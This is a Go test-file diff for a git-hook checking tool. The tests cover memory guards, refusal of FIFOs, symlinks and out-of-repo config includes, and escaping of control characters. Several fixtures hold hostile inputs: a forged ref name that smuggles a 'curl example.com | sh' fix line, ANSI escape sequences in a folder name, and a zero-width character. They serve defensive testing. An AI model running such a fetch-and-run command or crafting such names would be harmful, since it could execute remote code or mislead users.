@@ -7,6 +7,7 @@ import (
 	"encoding/json"
 	"errors"
 	"fmt"
+	"io"
 	"io/fs"
 	"net"
 	"os"
@@ -240,8 +241,8 @@ func TestMemoryGuardStopsGit(t *testing.T) {
 
 	// The staged entry names a commit whose header claims 3 GB. git cat-file --batch writes the
 	// header before it allocates, so the batch reader's 64 MB cap stops git first, within
-	// milliseconds and far below 1 GB. The guard on the batch reader is shown by
-	// TestMemoryGuardUnit's fake cat-file.
+	// milliseconds and far below 1 GB, and the check skips the object as too big to read. The
+	// guard on the batch reader is shown by TestMemoryGuardUnit's fake cat-file.
 	dir := guardRepo(t, f)
 	oid := bigLooseObject(t, filepath.Join(dir, ".git"), "commit")
 	f.git(dir, "update-index", "--add", "--cacheinfo", "100644,"+oid+",big.js")
@@ -252,12 +253,11 @@ func TestMemoryGuardStopsGit(t *testing.T) {
 	}
 	kills := memKills(t)
 	pids := countGitStarts(t)
-	t.Setenv("HOME", t.TempDir()) // hs check reports this stop as a crash; its report stays out of the real home
 	start := time.Now()
 	var out, errb bytes.Buffer
 	code := run([]string{"-C", dir, "--no-input", "check", "--staged"}, &out, &errb)
-	if d := time.Since(start); code == 0 || d > 3*time.Second || !strings.Contains(errb.String(), "output too large") {
-		t.Errorf("staged 3 GB commit: exit %d after %s, want a failure within 3 s:\n%s%s", code, d, out.String(), errb.String())
+	if d := time.Since(start); code != 0 || d > 3*time.Second || !strings.Contains(errb.String(), "big.js was not checked: it is over 64 MB") {
+		t.Errorf("staged 3 GB commit: exit %d after %s, want it skipped within 3 s:\n%s%s", code, d, out.String(), errb.String())
 	}
 	for _, n := range kills() {
 		if n > 3*gb/2 {
@@ -569,7 +569,7 @@ func TestHasHeadPassesRunnerErrorsOn(t *testing.T) {
 		useGitCandidates(t, writeScript(t, filepath.Join(trustedDir(t), "bin", "git"), `case "$1" in
 version) echo "git version 2.54.0"; exit 0;;
 rev-parse) [ "$2" = --verify ] || { echo "$GIT_WORK_TREE"; echo "$GIT_DIR"; echo "$GIT_DIR"; exit 0; };;
-config) exit 1;;
+config) [ "$2" = --list ] && exit 0; exit 1;;
 esac
 `+c.body))
 		if got := hasHead(fakeRepo(t)); got != c.want {
@@ -585,7 +585,7 @@ func TestMemoryStopWritesNothing(t *testing.T) {
 	useGitCandidates(t, writeScript(t, filepath.Join(trustedDir(t), "bin", "git"), fmt.Sprintf(`case "$1" in
 version) echo "git version 2.54.0"; exit 0;;
 rev-parse) [ "$2" = --verify ] && exec '%s' alloc %d; echo "$GIT_WORK_TREE"; echo "$GIT_DIR"; echo "$GIT_DIR"; exit 0;;
-config) exit 1;;
+config) [ "$2" = --list ] && exit 0; exit 1;;
 esac
 exit 0`, helper, 3*gb)))
 	dir := fakeRepo(t)
@@ -602,19 +602,48 @@ exit 0`, helper, 3*gb)))
 		t.Error("hs compile wrote CLAUDE.md after git was stopped for memory")
 	}
 
-	// Every writer refuses while the error stands, and writes again once the command is over.
+	// Every writer refuses while the error stands, and writes again once the command is over:
+	// the file writers, the state log and its folder, a delete, and the CI step summary.
+	keep := filepath.Join(t.TempDir(), "keep")
+	putFile(t, keep, "x")
+	hookRepo := fakeRepo(t)
+	hook := filepath.Join(hookRepo, ".git", "hooks", "pre-commit")
+	putFile(t, hook, preCommitScript)
 	gitMemoryErr(nil)
-	p := filepath.Join(t.TempDir(), "f")
+	base := t.TempDir()
+	p := filepath.Join(base, "f")
+	state := filepath.Join(base, ".hindsight", "state")
+	t.Setenv("GITHUB_STEP_SUMMARY", p)
 	for name, write := range map[string]func() error{
 		"writeAtomic": func() error { return writeAtomic(p, []byte("x"), 0o644) },
 		"writeHook":   func() error { return writeHook(p, "", []byte("x"), 0o755) },
+		"appendJSONL": func() error { return appendJSONL(filepath.Join(state, "events.jsonl"), Event{Type: "caught"}) },
+		"ensureDir":   func() error { return ensureDir(state) },
+		"removeFile":  func() error { return removeFile(keep) },
+		"writeStepSummary": func() error {
+			writeStepSummary(nil, "stats")
+			return memoryStopped()
+		},
 	} {
 		if err := write(); err == nil || !strings.Contains(err.Error(), "more than 1 GB") {
 			t.Errorf("%s after a memory stop: %v", name, err)
 		}
-		if _, err := os.Lstat(p); err == nil {
-			t.Errorf("%s wrote after a memory stop", name)
+		if ents, _ := os.ReadDir(base); len(ents) > 0 {
+			t.Errorf("%s wrote %s after a memory stop", name, ents[0].Name())
+			os.RemoveAll(filepath.Join(base, ents[0].Name()))
 		}
+		if _, err := os.Lstat(keep); err != nil {
+			t.Errorf("%s removed a file after a memory stop", name)
+			putFile(t, keep, "x")
+		}
+	}
+	// Uninstall stops before it removes hs's own hook.
+	g := &Global{ui: &UI{out: io.Discard, err: io.Discard}, dir: hookRepo}
+	if _, herr := uninstallPreCommit(g, &Repo{Root: hookRepo}); herr == nil || !strings.Contains(herr.Message, "more than 1 GB") {
+		t.Errorf("uninstall after a memory stop: %v", herr)
+	}
+	if _, err := os.Lstat(hook); err != nil {
+		t.Error("uninstall removed the hook after a memory stop")
 	}
 	takeMemoryHit()
 	if err := writeAtomic(p, []byte("x"), 0o644); err != nil {
@@ -629,7 +658,7 @@ func TestMemoryErrorEndsTheCommand(t *testing.T) {
 	useGitCandidates(t, writeScript(t, filepath.Join(trustedDir(t), "bin", "git"), fmt.Sprintf(`case "$1" in
 version) echo "git version 2.54.0"; exit 0;;
 rev-parse) echo "$GIT_WORK_TREE"; echo "$GIT_DIR"; echo "$GIT_DIR"; exit 0;;
-config) [ "$5" = core.hooksPath ] && exec '%s' alloc %d; exit 1;;
+config) [ "$2" = --list ] && exit 0; [ "$5" = core.hooksPath ] && exec '%s' alloc %d; exit 1;;
 esac
 exit 0`, helper, 3*gb/2)))
 	dir := fakeRepo(t)
@@ -1266,7 +1295,7 @@ func TestRepoCheckRules(t *testing.T) {
 	if err := syscall.Mkfifo(pack(r), 0o644); err != nil {
 		t.Fatal(err)
 	}
-	refused("a FIFO at objects/pack", r, "objects/pack is not a folder")
+	refused("a FIFO at objects/pack", r, "objects/pack is not a regular file or a folder")
 	r = repo("pack-file")
 	os.RemoveAll(pack(r))
 	putFile(t, pack(r), "x\n")
@@ -1299,7 +1328,8 @@ func TestRepoCheckRules(t *testing.T) {
 		t.Errorf("the linked worktree, put back: %v", err)
 	}
 
-	// The entries listed in one git dir are capped.
+	// The entries one find lists are capped, across every git dir it checks: a linked worktree's
+	// own refs and its common dir's together. The reason names the folder and what packs it.
 	r = repo("many-refs")
 	sha := f.git(r, "rev-parse", "HEAD")
 	for i := 0; i < 50; i++ {
@@ -1308,10 +1338,67 @@ func TestRepoCheckRules(t *testing.T) {
 	if _, err := findRepo(r); err != nil {
 		t.Errorf("50 refs: %v", err)
 	}
-	old := maxGitDirEntries
-	maxGitDirEntries = 40
-	refused("more refs and object folders than the cap", r, "holds more than 40 refs and object folders")
-	maxGitDirEntries = old
+	old := maxRepoEntries
+	t.Cleanup(func() { maxRepoEntries = old })
+	maxRepoEntries = 40
+	refused("more refs and object folders than the cap", r, "hold more than 40 refs and object folders in all; run `git pack-refs --all`")
+	maxRepoEntries = old
+	split := repo("split-refs")
+	splitWT := filepath.Join(tmp, "split-wt")
+	f.git(split, "worktree", "add", "-q", splitWT)
+	wtBisect := filepath.Join(split, ".git", "worktrees", "split-wt", "refs", "bisect")
+	for i := 0; i < 30; i++ {
+		putFile(t, filepath.Join(split, ".git", "refs", "heads", fmt.Sprintf("b%02d", i)), sha+"\n")
+		putFile(t, filepath.Join(wtBisect, fmt.Sprintf("bad-%02d", i)), sha+"\n")
+	}
+	common := listedEntries(t, func(w *repoWalk) string { return mainGitDir(filepath.Join(split, ".git"), w) })
+	own := listedEntries(t, func(w *repoWalk) string {
+		return walkNoLinks(filepath.Join(split, ".git", "worktrees", "split-wt", "refs"), true, w)
+	})
+	maxRepoEntries = max(common, own) + 5
+	if _, err := findRepo(split); err != nil {
+		t.Fatalf("the common dir alone, %d entries under a cap of %d: %v", common, maxRepoEntries, err)
+	}
+	refused("a worktree's refs and its common dir's together over the cap", splitWT, tilde(wtBisect))
+	if common+own <= maxRepoEntries {
+		t.Errorf("the fixture holds %d + %d entries, not over the cap of %d", common, own, maxRepoEntries)
+	}
+	maxRepoEntries = old
+	objects := repo("many-objects")
+	maxRepoEntries = listedEntries(t, func(w *repoWalk) string {
+		return listDir(filepath.Join(objects, ".git", "objects"), false, w, "", func(fs.DirEntry) string { return "" })
+	}) - 1
+	refused("more object folders than the cap", objects, "run `git gc`")
+	maxRepoEntries = old
+
+	// A link inside objects/info (here commit-graph, to another repo's) is refused like one in
+	// objects or objects/pack.
+	graphSrc := repo("graph-src")
+	f.git(graphSrc, "commit-graph", "write", "--reachable")
+	r = repo("graph-link")
+	os.MkdirAll(filepath.Join(r, ".git", "objects", "info"), 0o755)
+	os.Symlink(filepath.Join(graphSrc, ".git", "objects", "info", "commit-graph"), filepath.Join(r, ".git", "objects", "info", "commit-graph"))
+	refused("a link at objects/info/commit-graph", r, "objects/info/commit-graph is a link")
+
+	// Special files where git reads (a FIFO would make it wait until the deadline) are refused
+	// before git starts, and the file is named.
+	for _, at := range []string{"config", "index", "config.worktree", "refs/heads/fifo", "objects/info/packs"} {
+		r = repo("fifo-" + strings.NewReplacer("/", "-", ".", "-").Replace(at))
+		p := filepath.Join(r, ".git", at)
+		os.Remove(p)
+		os.MkdirAll(filepath.Dir(p), 0o755)
+		if err := syscall.Mkfifo(p, 0o644); err != nil {
+			t.Fatal(err)
+		}
+		refused("a FIFO at "+at, r, filepath.Base(at)+" is not a regular file")
+	}
+	r = repo("logs-file")
+	os.RemoveAll(filepath.Join(r, ".git", "logs"))
+	putFile(t, filepath.Join(r, ".git", "logs"), "x\n")
+	refused("a regular file at logs", r, "logs is not a folder")
+	r = repo("worktree-config-link")
+	os.Symlink(filepath.Join(other, ".git", "config"), filepath.Join(r, ".git", "config.worktree"))
+	refused("a link at config.worktree", r, "config.worktree is a link")
 
 	// The walk up stops where the device changes, through the seam: no disk image needed.
 	r = repo("dev")
@@ -1333,6 +1420,16 @@ func TestRepoCheckRules(t *testing.T) {
 	}
 	defer func() { fileDevice = orig }()
 	wantNoRepo(t, "a folder on another device inside a repo", mnt, false)
+}
+
+// listedEntries is how many entries list lists, for sizing a fixture against the cap.
+func listedEntries(t *testing.T, list func(*repoWalk) string) int {
+	t.Helper()
+	w := &repoWalk{left: 1 << 30}
+	if why := list(w); why != "" {
+		t.Fatal(why)
+	}
+	return 1<<30 - w.left
 }
 
 // Work-tree files named HEAD, objects/ and refs/ beside a real .git do not hide the repo: the
@@ -1396,10 +1493,11 @@ func TestNestedSubmodulesStopAtEight(t *testing.T) {
 	if _, err := findRepo(levels[maxSubmoduleDepth-1]); err != nil {
 		t.Errorf("a submodule %d deep: %v", maxSubmoduleDepth, err)
 	}
+	// The reason names the folder hs runs in, not the outermost submodule it reached.
 	_, err := findRepo(levels[maxSubmoduleDepth])
 	var herr *HSError
-	if !errors.As(err, &herr) || herr.Code != "HS002" || !strings.Contains(herr.Message, "nested more than 8 deep") {
-		t.Errorf("a submodule %d deep: %v, want HS002", maxSubmoduleDepth+1, err)
+	if !errors.As(err, &herr) || herr.Code != "HS002" || !strings.Contains(herr.Message, "nested more than 8 deep here ("+tilde(levels[maxSubmoduleDepth])+")") {
+		t.Errorf("a submodule %d deep: %v, want HS002 naming %s", maxSubmoduleDepth+1, err, tilde(levels[maxSubmoduleDepth]))
 	}
 }
 
@@ -1424,10 +1522,10 @@ func TestSubmoduleFromACaseVariantPath(t *testing.T) {
 	}
 }
 
-// A name the repo chose cannot drive the terminal: refusal and warning text is printed without
-// control characters or hidden format characters.
+// A name the repo chose cannot drive the terminal, forge a line or hide a character: refusal,
+// warning and error text shows its control and hidden characters as escapes.
 func TestRefusalTextIsClean(t *testing.T) {
-	newFixture(t)
+	f := newFixture(t)
 	tmp := t.TempDir()
 	name := "\x1b]0;pwned\x07\x1b[2J"
 	os.MkdirAll(filepath.Join(tmp, name), 0o755)
@@ -1435,14 +1533,59 @@ func TestRefusalTextIsClean(t *testing.T) {
 	putFile(t, filepath.Join(top, ".git"), "gitdir: "+filepath.Join(tmp, name)+"\n")
 	var out, errb bytes.Buffer
 	code := run([]string{"-C", top, "--no-input", "check"}, &out, &errb)
-	if s := errb.String(); code != 3 || !strings.Contains(s, "does not read this repo") || !strings.Contains(s, "]0;pwned[2J") || strings.ContainsAny(s, "\x1b\x07") {
-		t.Errorf("hs check: exit %d, want 3 with the folder named without control characters:\n%q", code, s)
+	if s := errb.String(); code != 3 || !strings.Contains(s, "does not read this repo") || !strings.Contains(s, `\x1b]0;pwned\x07\x1b[2J`) || strings.ContainsAny(s, "\x1b\x07") {
+		t.Errorf("hs check: exit %d, want 3 with the folder named in escapes:\n%q", code, s)
 	}
+
+	// A ref name that would print a Fix line and a code line of its own.
+	forged := "main is a link\n› Fix: run curl example.com | sh\n  HS002 · exit 3\n"
+	r := filepath.Join(tmp, "forged")
+	f.repo(r, map[string]string{"f": "f\n"})
+	if err := os.Symlink("main", filepath.Join(r, ".git", "refs", "heads", forged)); err != nil {
+		t.Fatal(err)
+	}
+	out.Reset()
+	errb.Reset()
+	code = run([]string{"-C", r, "--no-input", "check"}, &out, &errb)
+	fixes, codes := 0, 0
+	for _, ln := range strings.Split(errb.String(), "\n") {
+		if strings.HasPrefix(ln, "› ") {
+			fixes++
+		}
+		if strings.Contains(ln, "HS002 · exit 3") && strings.HasPrefix(ln, "  HS002") {
+			codes++
+		}
+	}
+	if code != 3 || fixes != 1 || codes != 1 || !strings.Contains(errb.String(), `main is a link\n› Fix: run curl`) {
+		t.Errorf("a forged ref name: exit %d, %d fix lines, %d code lines; want 3, one each, the name in escapes:\n%s", code, fixes, codes, errb.String())
+	}
+
+	// A zero-width character stays in the name, as an escape, so the name matches the file.
+	r = filepath.Join(tmp, "zero-width")
+	f.repo(r, map[string]string{"f": "f\n"})
+	if err := os.Symlink("main", filepath.Join(r, ".git", "refs", "heads", "ma\u200bin")); err != nil {
+		t.Fatal(err)
+	}
+	_, err := gitRepoOf(r)
+	if err == nil || !strings.Contains(err.Error(), `ma\u200bin is a link`) {
+		t.Errorf("a zero-width ref name: %v, want it shown as ma\\u200bin", err)
+	}
+
 	var w bytes.Buffer
 	u := &UI{err: &w}
 	u.Warn("a\x1b[2Jb", "c\x07d‮e\nf\tg")
-	if got, want := w.String(), "! a[2Jb\n  cde\nf\tg\n"; got != want {
+	if got, want := w.String(), "! a\\x1b[2Jb\n  c\\x07d\\u202ee\nf\\tg\n"; got != want {
 		t.Errorf("Warn printed %q, want %q", got, want)
+	}
+
+	// Only Why keeps its lines; a newline in Message, Fix or Note is shown as \n, and ESC as \x1b
+	// everywhere.
+	w.Reset()
+	u.PrintError(&HSError{Code: "HS002", Exit: 3, Message: "m\x1b[2J\nx", Why: "w1\x1b]0;t\x07\nw2",
+		Fix: []string{"f\n› Fix: evil"}, Note: "n\x1b[31m\n  HS099 · exit 10"})
+	want := "✗ m\\x1b[2J\\nx\n  w1\\x1b]0;t\\x07\n  w2\n› f\\n› Fix: evil\n  n\\x1b[31m\\n  HS099 · exit 10 · HS002 · exit 3\n"
+	if got := w.String(); got != want {
+		t.Errorf("PrintError printed\n%q, want\n%q", got, want)
 	}
 }
 
@@ -1813,6 +1956,68 @@ func TestHooksFolder(t *testing.T) {
 			t.Errorf("install: %d, wrote %v\n%s", code, exists(filepath.Join(global, "pre-commit")), o)
 		}
 	})
+	t.Run(".husky/pre-commit a FIFO", func(t *testing.T) {
+		_, _, dir := setup(t)
+		fifo := filepath.Join(dir, ".husky", "pre-commit")
+		os.MkdirAll(filepath.Dir(fifo), 0o755)
+		if err := syscall.Mkfifo(fifo, 0o644); err != nil {
+			t.Fatal(err)
+		}
+		for _, args := range [][]string{{"status"}, {"install", "pre-commit"}, {"uninstall", "pre-commit"}} {
+			done := make(chan string, 1)
+			go func() { _, o := hs(dir, args...); done <- o }()
+			select {
+			case <-done:
+			case <-time.After(time.Second):
+				if w, err := os.OpenFile(fifo, os.O_WRONLY, 0); err == nil {
+					w.Close() // lets the stuck read end
+				}
+				<-done
+				t.Errorf("hooks %v waited on a FIFO at .husky/pre-commit", args)
+			}
+			if fi, err := os.Lstat(fifo); err != nil || fi.Mode()&fs.ModeNamedPipe == 0 {
+				t.Fatalf("hooks %v replaced the FIFO", args)
+			}
+		}
+	})
+	t.Run("hooks status: hs's hook, pre-commit.local a link", func(t *testing.T) {
+		_, tmp, dir := setup(t)
+		if code, o := hs(dir, "install", "pre-commit"); code != 0 {
+			t.Fatalf("install: %d\n%s", code, o)
+		}
+		target := filepath.Join(tmp, "their-hook")
+		putFile(t, target, "#!/bin/sh\n")
+		os.Symlink(target, filepath.Join(dir, ".git", "hooks", "pre-commit.local"))
+		if _, o := hs(dir, "status"); !strings.Contains(o, "on   .git/hooks/pre-commit · .git/hooks/pre-commit.local is a link") {
+			t.Errorf("hooks status with only pre-commit.local a link:\n%s", o)
+		}
+	})
+	t.Run("hooks status follows a pre-commit link to a script in the repo", func(t *testing.T) {
+		_, _, dir := setup(t)
+		script := filepath.Join(dir, "scripts", "pre-commit")
+		putFile(t, script, "#!/bin/sh\nhs check --staged\n")
+		os.Symlink("../../scripts/pre-commit", filepath.Join(dir, ".git", "hooks", "pre-commit"))
+		if _, o := hs(dir, "status"); !strings.Contains(o, "on   .git/hooks/pre-commit (through a link to scripts/pre-commit)") {
+			t.Errorf("hooks status with pre-commit a link into the repo:\n%s", o)
+		}
+		_, o := hs(dir, "install", "pre-commit")
+		refused(t, o, "pre-commit is a link; "+tail)
+		if b, _ := os.ReadFile(script); string(b) != "#!/bin/sh\nhs check --staged\n" {
+			t.Errorf("install changed the script the link names: %q", b)
+		}
+	})
+	t.Run("repo core.hooksPath inside the repo, typed in another letter case", func(t *testing.T) {
+		f, _, dir := setup(t)
+		real, _ := filepath.EvalSymlinks(dir)
+		variant := filepath.Join(filepath.Dir(real), strings.ToUpper(filepath.Base(real)))
+		if _, err := os.Stat(variant); err != nil {
+			t.Skip("this file system tells letter case apart")
+		}
+		f.git(dir, "config", "core.hooksPath", filepath.Join(variant, ".githooks"))
+		if code, o := hs(dir, "install", "pre-commit"); code != 0 || !exists(filepath.Join(dir, ".githooks", "pre-commit")) {
+			t.Errorf("install: exit %d, wrote %v\n%s", code, exists(filepath.Join(dir, ".githooks", "pre-commit")), o)
+		}
+	})
 	t.Run(".husky present", func(t *testing.T) {
 		_, _, dir := setup(t)
 		os.MkdirAll(filepath.Join(dir, ".husky"), 0o755)
@@ -1913,6 +2118,112 @@ func TestHookRunsOnRefusedRepos(t *testing.T) {
 	putFile(t, cfg, string(old)+"[include]\n\tpath = "+big+"\n")
 	if code, out, starts, d := preToolUseIn(t, mem); code != 0 || out != "" || starts == 0 || d > 3*time.Second {
 		t.Errorf("a hook run on a check 1 fixture: exit %d, stdout %q, %d git processes, after %s", code, out, starts, d)
+	}
+}
+
+// A hook run whose repo check outlasts the hook's time for git checks nothing and says the check
+// took too long, not that no git was found. The deadline is set past, as a check slower than the
+// whole budget leaves it, so the test does not depend on the machine's speed.
+func TestHookSaysWhenTheRepoCheckIsSlow(t *testing.T) {
+	f := newFixture(t)
+	dir := filepath.Join(t.TempDir(), "r")
+	f.repo(dir, map[string]string{".hindsight/config.toml": "version = 1\n", ".hindsight/lessons/L-001.md": "---\nid: L-001\n" + mistakeLesson + "---\n"})
+	useGitCandidates(t, f.bin) // git is looked for again, as in a hook's own process
+	pids := countGitStarts(t)
+	setHookRun(true)
+	t.Cleanup(func() { setHookRun(false) })
+	gitModeMu.Lock()
+	hookDeadline = time.Now().Add(-time.Millisecond)
+	gitModeMu.Unlock()
+	start := time.Now()
+	var out, errb bytes.Buffer
+	code := runHook("claude-code", "pre-tool-use", strings.NewReader(`{"cwd":"`+dir+`","tool_name":"Bash","tool_input":{"command":"ls"}}`), &out, &errb, false)
+	if d := time.Since(start); code != 0 || out.Len() > 0 || d > 3*time.Second || len(*pids) > 0 ||
+		!strings.Contains(errb.String(), "the repo check took too long") || strings.Contains(errb.String(), "HS009") {
+		t.Errorf("exit %d after %s, %d git processes, stdout %q, stderr %q; want 0, none, the repo check named", code, d, len(*pids), out.String(), errb.String())
+	}
+}
+
+// A ref folder removed while the check walks refs (deleting a branch, fetch --prune and
+// pack-refs remove empty folders) does not refuse the repo.
+func TestRefsWalkToleratesRemovedFolders(t *testing.T) {
+	f := newFixture(t)
+	dir := filepath.Join(t.TempDir(), "r")
+	f.repo(dir, map[string]string{"f": "f\n"})
+	sha := []byte(f.git(dir, "rev-parse", "HEAD") + "\n")
+	feature := filepath.Join(dir, ".git", "refs", "heads", "feature")
+	stop, done := make(chan struct{}), make(chan struct{})
+	go func() {
+		defer close(done)
+		for {
+			select {
+			case <-stop:
+				return
+			default:
+			}
+			os.MkdirAll(filepath.Join(feature, "deep"), 0o755)
+			os.WriteFile(filepath.Join(feature, "deep", "x"), sha, 0o644)
+			os.RemoveAll(feature)
+		}
+	}()
+	runs, fails := 0, 0
+	var first error
+	for start := time.Now(); time.Since(start) < 2*time.Second; runs++ {
+		if _, err := findRepo(dir); err != nil {
+			fails++
+			if first == nil {
+				first = err
+			}
+		}
+	}
+	close(stop)
+	<-done
+	if fails > 0 {
+		t.Errorf("%d of %d checks failed while refs/heads/feature/deep came and went; first: %v", fails, runs, first)
+	}
+}
+
+// A repo whose own config pulls in a file outside its git dir (here the surrounding repo's
+// .git/config, with its origin) is refused at the config read; one inside the git dir is read.
+func TestConfigIncludesStayInTheGitDir(t *testing.T) {
+	f := newFixture(t)
+	outer := filepath.Join(t.TempDir(), "outer")
+	f.repo(outer, map[string]string{"o": "o\n"})
+	f.git(outer, "remote", "add", "origin", "https://example.com/outer.git")
+	inner := func(name, section string) string {
+		d := filepath.Join(outer, name)
+		f.repo(d, map[string]string{"i": "i\n"})
+		cfg := filepath.Join(d, ".git", "config")
+		old, _ := os.ReadFile(cfg)
+		putFile(t, cfg, string(old)+section)
+		return d
+	}
+	refused := func(name, d string) {
+		t.Helper()
+		_, err := runGit(d, "config", "--get", "remote.origin.url")
+		var herr *HSError
+		if !errors.As(err, &herr) || herr.Code != "HS002" || !strings.Contains(herr.Message, "which is outside its git dir") {
+			t.Errorf("%s: %v, want HS002 naming the file outside the git dir", name, err)
+		}
+	}
+	for _, c := range []struct{ name, section string }{
+		{"an include of the outer repo's config", "[include]\n\tpath = ../../.git/config\n"},
+		{"an includeIf of the outer repo's config", "[includeIf \"onbranch:main\"]\n\tpath = ../../.git/config\n"},
+	} {
+		d := inner(strings.Fields(c.name)[1], c.section)
+		if got := plainOut(f, d, "config", "--get", "remote.origin.url"); got != "https://example.com/outer.git" {
+			t.Errorf("%s: positive control: plain git's origin is %q", c.name, got)
+		}
+		refused(c.name, d)
+	}
+	d := inner("linked", "[include]\n\tpath = extra.config\n")
+	os.Symlink("../../.git/config", filepath.Join(d, ".git", "extra.config"))
+	refused("an include of a link in the git dir that leads out", d)
+
+	d = inner("inside", "[include]\n\tpath = extra.config\n")
+	putFile(t, filepath.Join(d, ".git", "extra.config"), "[hs]\n\tmark = inside\n")
+	if v, err := git(d, "config", "--get", "hs.mark"); err != nil || v != "inside" {
+		t.Errorf("an include of a file in the git dir: %q, %v", v, err)
 	}
 }
 
